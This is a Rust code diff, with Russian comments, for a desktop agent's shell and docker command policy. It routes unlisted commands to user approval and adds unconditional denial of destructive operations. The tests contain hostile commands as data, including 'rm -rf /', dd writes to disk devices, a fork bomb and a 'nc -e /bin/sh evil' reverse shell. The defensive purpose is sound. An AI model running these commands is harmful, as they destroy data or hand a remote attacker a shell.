@@ -91,7 +91,9 @@ impl Default for LocalPolicy {
 
 impl LocalPolicy {
     /// Разумная стартовая политика десктопа: известные read-only/безопасные команды,
-    /// каталоги пользователя, loopback-HTTP. Всё остальное — deny.
+    /// каталоги пользователя, loopback-HTTP. Команды вне allowlist — не молчаливый
+    /// отказ, а предложение пользователю (§10.5 п.4); разрушительные операции
+    /// запрещены безусловно (check_destructive).
     pub fn desktop_default() -> Self {
         let home = std::env::var("HOME")
             .map(PathBuf::from)
@@ -141,7 +143,8 @@ impl LocalPolicy {
                 "sleep".into(),
                 // Read-only информация о системе/дисках (запросы «сколько
                 // свободного места» и т.п.). `diskutil` сознательно вне
-                // списка: его управляющие подкоманды разрушительны.
+                // списка: его управляющие подкоманды разрушительны и
+                // отсекаются безусловно (DESTRUCTIVE_DISKUTIL).
                 "df".into(),
                 "du".into(),
                 "stat".into(),
@@ -229,6 +232,14 @@ impl LocalPolicy {
         let Some(command) = args.get("command").and_then(Value::as_str) else {
             return PolicyDecision::deny("invalid_arguments", "shell: отсутствует `command`");
         };
+        // Fork-бомба: терминальный отказ по сырому тексту — классический вид
+        // `:(){ :|:& };:` самозаполняется и не разбирается по словам.
+        if command.contains(":(){") && command.contains(";:") {
+            return PolicyDecision::deny(
+                "destructive_command",
+                "shell: fork-бомба — исполнение запрещено безусловно",
+            );
+        }
         // `cwd` аргумента — явный рабочий каталог вызова (§12.1): те же
         // проверки разрешённых корней, что и у working_directory запроса.
         if let Some(cwd) = args.get("cwd").and_then(Value::as_str) {
@@ -255,41 +266,137 @@ impl LocalPolicy {
             .map(PathBuf::from)
             .or_else(|| request.working_directory.as_ref().map(PathBuf::from))
             .or_else(|| std::env::current_dir().ok());
-        if let Err(decision) = self.check_shell_invocations(command, dir.as_deref(), 0) {
-            return decision;
-        }
+        // Команда вне allowlist — не молчаливый отказ, а предложение
+        // пользователю: он видит команду и решает (§10.5 п.4). Разрушительные
+        // команды отсекаются раньше, внутри проверок вызовов.
+        let mut reasons = match self.check_shell_invocations(command, dir.as_deref(), 0) {
+            Err(decision) => return decision,
+            Ok(reasons) => reasons,
+        };
         if self.shell_allow_arbitrary {
-            return PolicyDecision::allow(
-                true,
-                vec![PolicyReason {
-                    code: "arbitrary_shell".into(),
-                    detail: "неограниченный shell требует решения пользователя".into(),
-                }],
-            );
-        }
-        if self
+            reasons.push(PolicyReason {
+                code: "arbitrary_shell".into(),
+                detail: "неограниченный shell требует решения пользователя".into(),
+            });
+        } else if !self
             .shell_command_allowlist
             .iter()
             .any(|allowed| allowed == first)
         {
-            PolicyDecision::allow(false, Vec::new())
-        } else {
-            PolicyDecision::deny(
-                "command_not_allowed",
-                format!("команда `{first}` не входит в allowlist shell"),
-            )
+            reasons.push(PolicyReason {
+                code: "command_needs_approval".into(),
+                detail: format!(
+                    "команда `{first}` не входит в allowlist shell — требуется решение пользователя"
+                ),
+            });
         }
+        PolicyDecision::allow(!reasons.is_empty(), reasons)
+    }
+
+    /// Терминальный отказ для конкретной команды сегмента: разрушительные
+    /// операции (стирание дисков, форматирование, рекурсивное удаление
+    /// защищённых корней) запрещены безусловно — даже решение пользователя
+    /// не предлагается (§17.2). `args` — аргументы после имени команды.
+    fn check_destructive(
+        &self,
+        name: &str,
+        args: &[String],
+        dir: Option<&Path>,
+    ) -> Result<Vec<PolicyReason>, PolicyDecision> {
+        let deny = |detail: String| {
+            Err(PolicyDecision::deny("destructive_command", detail))
+        };
+        if name == "rm" && is_recursive_rm(args) {
+            // Рекурсивное удаление защищённых корней (дом, разрешённые каталоги,
+            // их предки, корень ФС) — невосстановимая потеря данных.
+            for target in rm_targets(args) {
+                match resolve_rm_target(&target, dir) {
+                    Some(path) if self.is_protected_path(&path) => {
+                        return deny(format!(
+                            "rm -r: цель `{target}` накрывает защищённый каталог — отказ безусловно"
+                        ));
+                    }
+                    // Некорректный путь при рекурсивном удалении — всегда отказ:
+                    // грубый разбор не обязан угадывать его реальный охват.
+                    None => {
+                        return deny(format!(
+                            "rm -r: некорректная цель `{target}` — отказ безусловно"
+                        ));
+                    }
+                    _ => {}
+                }
+            }
+            return Ok(Vec::new());
+        }
+        if name == "find" && args.iter().any(|w| w == "-delete") {
+            // `find` входит в allowlist — при `-delete` корень поиска должен
+            // лежать в разрешённых каталогах: иначе он стирает что угодно
+            // мимо политики. Внутри корней `-delete` — легитимная чистка
+            // (удаляются только совпавшие записи).
+            let Some(root) = args.iter().find(|w| !w.starts_with('-')) else {
+                return Ok(Vec::new());
+            };
+            let Some(path) = resolve_rm_target(root, dir) else {
+                return deny(format!(
+                    "find -delete: некорректный корень `{root}` — отказ безусловно"
+                ));
+            };
+            if !self
+                .allowed_working_dirs
+                .iter()
+                .any(|allowed| path.starts_with(allowed))
+            {
+                return deny(format!(
+                    "find -delete: корень `{root}` вне разрешённых каталогов — отказ безусловно"
+                ));
+            }
+            return Ok(Vec::new());
+        }
+        if name == "dd" && args.iter().any(|w| w.starts_with("of=/dev/")) {
+            return deny("dd: низкоуровневая запись в устройство — отказ безусловно".into());
+        }
+        if name.starts_with("mkfs") || name.starts_with("newfs") {
+            return deny(format!("{name}: форматирование файловой системы — отказ безусловно"));
+        }
+        if name == "diskutil" {
+            if let Some(sub) = args.iter().find(|w| !w.starts_with('-')) {
+                if DESTRUCTIVE_DISKUTIL.contains(&sub.as_str()) {
+                    return deny(format!(
+                        "diskutil {sub}: разрушительная операция с диском — отказ безусловно"
+                    ));
+                }
+            }
+        }
+        Ok(Vec::new())
+    }
+
+    /// Защищённый путь: корень файловой системы, каталог пользователя или
+    /// разрешённый корень (путь накрывает их целиком либо совпадает с ними).
+    fn is_protected_path(&self, path: &Path) -> bool {
+        if path == Path::new("/") {
+            return true;
+        }
+        let covers = |root: &Path| root.starts_with(path);
+        if let Ok(home) = std::env::var("HOME") {
+            let home = PathBuf::from(home);
+            if home == path || covers(&home) {
+                return true;
+            }
+        }
+        self.allowed_working_dirs.iter().any(|root| root == path || covers(root))
     }
 
     /// Проверка вызовов в командной строке shell: docker/compose проходят
     /// проверки соответствующих исполнителей (§12.3). Сегменты разделяются
     /// операторами shell; подстановки `$(...)`/backticks проверяются рекурсивно.
+    /// Возвращает причины, требующие решения пользователя (Ok), либо
+    /// терминальный отказ (Err).
     fn check_shell_invocations(
         &self,
         command: &str,
         dir: Option<&Path>,
         depth: u8,
-    ) -> Result<(), PolicyDecision> {
+    ) -> Result<Vec<PolicyReason>, PolicyDecision> {
         if depth > 3 {
             // Отказ вместо пропуска: глубокая вложенность маскирует вызовы
             // от грубого разбора командной строки.
@@ -299,13 +406,14 @@ impl LocalPolicy {
             ));
         }
         let (segments, substitutions) = scan_shell(command);
+        let mut reasons = Vec::new();
         for words in &segments {
-            self.check_command_words(words, dir, depth)?;
+            reasons.extend(self.check_command_words(words, dir, depth)?);
         }
         for text in &substitutions {
-            self.check_shell_invocations(text, dir, depth + 1)?;
+            reasons.extend(self.check_shell_invocations(text, dir, depth + 1)?);
         }
-        Ok(())
+        Ok(reasons)
     }
 
     /// Первая значимая команда сегмента: обёртки (sudo, env, sh -c, ...)
@@ -315,9 +423,9 @@ impl LocalPolicy {
         words: &[String],
         dir: Option<&Path>,
         depth: u8,
-    ) -> Result<(), PolicyDecision> {
+    ) -> Result<Vec<PolicyReason>, PolicyDecision> {
         let Some((name, rest)) = words.split_first() else {
-            return Ok(());
+            return Ok(Vec::new());
         };
         match shell_name(name).as_str() {
             "docker" => self.check_docker_cli(rest, dir, depth),
@@ -332,31 +440,34 @@ impl LocalPolicy {
             "eval" => self.check_shell_invocations(&rest.join(" "), dir, depth + 1),
             "sh" | "bash" | "zsh" | "dash" | "ksh" => match flag_value(rest, &["-c"]) {
                 Some(script) => self.check_shell_invocations(script, dir, depth + 1),
-                None => Ok(()),
+                None => Ok(Vec::new()),
             },
-            _ => Ok(()),
+            // Обычная команда: сначала разрушительность (терминально),
+            // остальное решает allowlist shell (check_shell).
+            _ => self.check_destructive(&shell_name(name), rest, dir),
         }
     }
 
     /// Проверки docker-исполнителя (§12.3) для вызовов через shell: allowlist
     /// контейнеров, ограниченный exec. Неизвестные подкоманды запрещены:
     /// `docker run`/`rm`/`kill` создают и уничтожают контейнеры в обход
-    /// allowlist (deny-by-default, §10.7).
+    /// allowlist (deny-by-default, §10.7). Команда exec вне allowlist —
+    /// предложение пользователю (причина возвращается наверх).
     fn check_docker_cli(
         &self,
         words: &[String],
         dir: Option<&Path>,
         depth: u8,
-    ) -> Result<(), PolicyDecision> {
+    ) -> Result<Vec<PolicyReason>, PolicyDecision> {
         if words.first().map(String::as_str) == Some("compose") {
             return self.check_compose_cli(&words[1..], dir);
         }
         let leading = strip_flags(words, &[]);
         let Some((action, rest)) = leading.split_first() else {
-            return Ok(()); // `docker` без подкоманды — вывод справки
+            return Ok(Vec::new()); // `docker` без подкоманды — вывод справки
         };
         if DOCKER_READONLY.contains(&action.as_str()) {
-            return Ok(());
+            return Ok(Vec::new());
         }
         if !DOCKER_CONTAINER_ACTIONS.contains(&action.as_str()) {
             return Err(PolicyDecision::deny(
@@ -390,25 +501,29 @@ impl LocalPolicy {
                 ));
             }
             let inner_name = shell_name(inner.first().map(String::as_str).unwrap_or_default());
+            let mut reasons = Vec::new();
             if !self.shell_allow_arbitrary
                 && !self.shell_command_allowlist.iter().any(|a| *a == inner_name)
             {
-                return Err(PolicyDecision::deny(
-                    "command_not_allowed",
-                    format!("docker exec: команда `{inner_name}` не входит в allowlist"),
-                ));
+                reasons.push(PolicyReason {
+                    code: "command_needs_approval".into(),
+                    detail: format!(
+                        "команда `{inner_name}` внутри docker exec не входит в allowlist — требуется решение пользователя"
+                    ),
+                });
             }
             // Команда exec исполняется внутри контейнера — вложенные вызовы
             // docker проверяются так же, как прямые.
-            self.check_command_words(inner, dir, depth)?;
+            reasons.extend(self.check_command_words(inner, dir, depth)?);
+            return Ok(reasons);
         }
-        Ok(())
+        Ok(Vec::new())
     }
 
     /// Проверки compose-исполнителя (§12.3) для `docker compose`/`docker-compose`
     /// через shell: каталог проекта из разрешённых корней, проект из allowlist,
     /// compose-файл — внутри каталога проекта.
-    fn check_compose_cli(&self, words: &[String], dir: Option<&Path>) -> Result<(), PolicyDecision> {
+    fn check_compose_cli(&self, words: &[String], dir: Option<&Path>) -> Result<Vec<PolicyReason>, PolicyDecision> {
         let project_dir = flag_value(words, &["--project-directory"])
             .map(PathBuf::from)
             .or_else(|| dir.map(PathBuf::from));
@@ -458,7 +573,7 @@ impl LocalPolicy {
                 format!("compose: неизвестное действие `{action}`"),
             ));
         }
-        Ok(())
+        Ok(Vec::new())
     }
 
     fn check_docker(&self, args: &Value) -> PolicyDecision {
@@ -493,9 +608,16 @@ impl LocalPolicy {
             if !self.shell_allow_arbitrary
                 && !self.shell_command_allowlist.iter().any(|a| a == first)
             {
-                return PolicyDecision::deny(
-                    "command_not_allowed",
-                    format!("команда `{first}` не входит в allowlist для exec"),
+                // Команда внутри exec вне allowlist — предложение пользователю,
+                // как и та же команда через shell (§10.5 п.4).
+                return PolicyDecision::allow(
+                    true,
+                    vec![PolicyReason {
+                        code: "command_needs_approval".into(),
+                        detail: format!(
+                            "команда `{first}` внутри docker exec не входит в allowlist — требуется решение пользователя"
+                        ),
+                    }],
                 );
             }
         }
@@ -618,6 +740,75 @@ impl LocalPolicy {
 
 /// Read-only подкоманды docker без адресации контейнера (снимок состояния).
 const DOCKER_READONLY: &[&str] = &["ps", "images", "version", "info", "help"];
+
+/// Разрушительные подкоманды `diskutil`: стирание/разметка дисков запрещены
+/// безусловно — даже решение пользователя не предлагается (§17.2).
+const DESTRUCTIVE_DISKUTIL: &[&str] = &[
+    "eraseDisk",
+    "eraseVolume",
+    "partitionDisk",
+    "reformat",
+    "resizeDisk",
+    "splitPartition",
+    "mergePartitions",
+    "addPartition",
+    "deletePartition",
+];
+
+/// Рекурсивный ли `rm`: флаги `-r`/`-R`/`--recursive`, включая составные
+/// (`-rf`, `-fr`). Длинные флаги проверяются точным совпадением, чтобы
+/// `--Interactive` не сработал как рекурсивный из-за буквы `r`.
+fn is_recursive_rm(args: &[String]) -> bool {
+    args.iter().any(|word| {
+        if let Some(long) = word.strip_prefix("--") {
+            return long == "recursive";
+        }
+        word.starts_with('-')
+            && word.len() > 1
+            && word[1..].chars().any(|c| c == 'r' || c == 'R')
+    })
+}
+
+/// Цели `rm`: позиционные слова после `--` и не-флаги до него.
+fn rm_targets(args: &[String]) -> Vec<String> {
+    let mut targets = Vec::new();
+    let mut after_dashdash = false;
+    for word in args {
+        if after_dashdash {
+            targets.push(word.clone());
+        } else if word == "--" {
+            after_dashdash = true;
+        } else if !word.starts_with('-') {
+            targets.push(word.clone());
+        }
+    }
+    targets
+}
+
+/// Развёртывание цели `rm`/`find` в абсолютный нормализованный путь:
+/// `~` и `$HOME` раскрываются в домашний каталог, `/*` — в корень,
+/// относительный путь — от рабочего каталога вызова. `None` —
+/// некорректный путь (например, выход за корень через `..`).
+fn resolve_rm_target(target: &str, dir: Option<&Path>) -> Option<PathBuf> {
+    let (base, _glob) = match target.strip_suffix("/*") {
+        Some(base) => (base, true),
+        None => (target, false),
+    };
+    let home = std::env::var("HOME").ok().map(PathBuf::from);
+    let expanded = if base == "~" || base == "$HOME" {
+        home?
+    } else if let Some(rest) = base.strip_prefix("~/").or(base.strip_prefix("$HOME/")) {
+        home?.join(rest)
+    } else {
+        PathBuf::from(base)
+    };
+    let absolute = if expanded.is_absolute() {
+        expanded
+    } else {
+        dir?.join(expanded)
+    };
+    normalize(&absolute).ok()
+}
 
 /// Подкоманды docker, чей первый позиционный аргумент — контейнер:
 /// проверяются по allowlist контейнеров (§12.3).
@@ -926,11 +1117,106 @@ mod tests {
     }
 
     #[test]
-    fn denies_shell_command_outside_allowlist() {
-        let decision =
-            permissive().evaluate(&make_request("shell", json!({"command": "rm -rf /"}), Some("/work")));
-        assert!(!decision.allowed);
-        assert_eq!(decision.reasons[0].code, "command_not_allowed");
+    fn shell_outside_allowlist_requires_human() {
+        // Команда вне allowlist — не молчаливый отказ, а предложение
+        // пользователю: allowed + require_human с понятной причиной (§10.5 п.4).
+        let decision = permissive().evaluate(&make_request(
+            "shell",
+            json!({"command": "curl https://example.com"}),
+            Some("/work"),
+        ));
+        assert!(decision.allowed, "{:?}", decision.reasons);
+        assert!(decision.require_human);
+        assert_eq!(decision.reasons[0].code, "command_needs_approval");
+
+        // Реальный кейс из UX: export вне allowlist — теперь согласуется,
+        // а не отклоняется без вопроса.
+        let desktop = LocalPolicy::desktop_default();
+        let export = desktop.evaluate(&make_request(
+            "shell",
+            json!({"command": "export PATH=$HOME/.nvm/versions/node/v22.20.0/bin:$PATH"}),
+            None,
+        ));
+        assert!(export.allowed, "{:?}", export.reasons);
+        assert!(export.require_human);
+    }
+
+    #[test]
+    fn rm_scoped_target_requires_human_but_protected_root_denied() {
+        let policy = permissive();
+        // Точка внутри разрешённого каталога — согласование, не отказ.
+        let scoped = policy.evaluate(&make_request(
+            "shell",
+            json!({"command": "rm -rf /work/proj/build"}),
+            Some("/work"),
+        ));
+        assert!(scoped.allowed);
+        assert!(scoped.require_human);
+        // Сам разрешённый корень и его предки — терминальный отказ.
+        for command in ["rm -rf /work", "rm -rf ..", "rm -rf /work/.."] {
+            let denied = policy.evaluate(&make_request(
+                "shell",
+                json!({"command": command}),
+                Some("/work"),
+            ));
+            assert!(!denied.allowed, "{command}: {:?}", denied.reasons);
+            assert_eq!(denied.reasons[0].code, "destructive_command", "{command}");
+        }
+    }
+
+    #[test]
+    fn destructive_commands_denied_unconditionally() {
+        // Разрушительные операции запрещены безусловно — и через обёртки
+        // (sudo, sh -c, подстановки), и в составе составных команд.
+        let policy = permissive();
+        for command in [
+            "rm -rf /",
+            "rm -rf ~",
+            "rm -rf $HOME",
+            "rm -rf /*",
+            "sudo rm -rf ~",
+            "sh -c \"rm -rf /\"",
+            "echo hi; rm -rf /",
+            "echo $(rm -rf /)",
+            "dd if=/dev/zero of=/dev/disk0",
+            "dd of=/dev/rdisk0 bs=1m",
+            "mkfs.ext4 /dev/sda1",
+            "newfs_apfs /dev/disk1s1",
+            ":(){ :|:& };:",
+        ] {
+            let denied = policy.evaluate(&make_request(
+                "shell",
+                json!({"command": command}),
+                Some("/work"),
+            ));
+            assert!(!denied.allowed, "{command}: {:?}", denied.reasons);
+            assert_eq!(denied.reasons[0].code, "destructive_command", "{command}");
+        }
+    }
+
+    #[test]
+    fn find_delete_outside_allowed_dirs_denied_scoped_allowed() {
+        let mut policy = permissive();
+        policy.shell_command_allowlist.push("find".into());
+        // Чистка внутри разрешённого каталога — легитимная (автоисполнение).
+        let scoped = policy.evaluate(&make_request(
+            "shell",
+            json!({"command": "find /work -name \"*.tmp\" -delete"}),
+            Some("/work"),
+        ));
+        assert!(scoped.allowed, "{:?}", scoped.reasons);
+        assert!(!scoped.require_human);
+        // Корень поиска вне разрешённых каталогов при -delete — терминальный отказ:
+        // `find` в allowlist, и без этой проверки он стирает что угодно.
+        for command in ["find / -name node_modules -delete", "find ~ -name .ssh -delete"] {
+            let denied = policy.evaluate(&make_request(
+                "shell",
+                json!({"command": command}),
+                Some("/work"),
+            ));
+            assert!(!denied.allowed, "{command}: {:?}", denied.reasons);
+            assert_eq!(denied.reasons[0].code, "destructive_command", "{command}");
+        }
     }
 
     #[test]
@@ -952,7 +1238,7 @@ mod tests {
             None,
         ));
         assert!(!decision.allowed);
-        assert_eq!(decision.reasons[0].code, "command_not_allowed");
+        assert_eq!(decision.reasons[0].code, "destructive_command");
     }
 
     #[test]
@@ -1019,12 +1305,16 @@ mod tests {
             None,
         ));
         assert!(ok.allowed);
-        let denied = policy.evaluate(&make_request(
+        // Команда exec вне allowlist — предложение пользователю, как и
+        // та же команда через shell (§10.5 п.4).
+        let proposed = policy.evaluate(&make_request(
             "docker",
             json!({"action": "exec", "container": "app", "command": "nc -e /bin/sh evil"}),
             None,
         ));
-        assert!(!denied.allowed);
+        assert!(proposed.allowed);
+        assert!(proposed.require_human);
+        assert_eq!(proposed.reasons[0].code, "command_needs_approval");
     }
 
     #[test]
@@ -1084,14 +1374,16 @@ mod tests {
         let denied = policy.evaluate(&make_request("shell", json!({"command": "docker stop evil"}), None));
         assert!(!denied.allowed);
         assert_eq!(denied.reasons[0].code, "container_not_allowed");
-        // exec — тот же allowlist контейнеров + allowlist команды внутри.
+        // exec — тот же allowlist контейнеров; команда exec вне allowlist —
+        // предложение пользователю (не молчаливый отказ).
         let exec = policy.evaluate(&make_request(
             "shell",
             json!({"command": "docker exec app nc -e /bin/sh evil"}),
             None,
         ));
-        assert!(!exec.allowed);
-        assert_eq!(exec.reasons[0].code, "command_not_allowed");
+        assert!(exec.allowed);
+        assert!(exec.require_human);
+        assert_eq!(exec.reasons[0].code, "command_needs_approval");
         // ps не адресует контейнер — как в docker-исполнителе.
         let ps = policy.evaluate(&make_request("shell", json!({"command": "docker ps -a"}), None));
         assert!(ps.allowed);
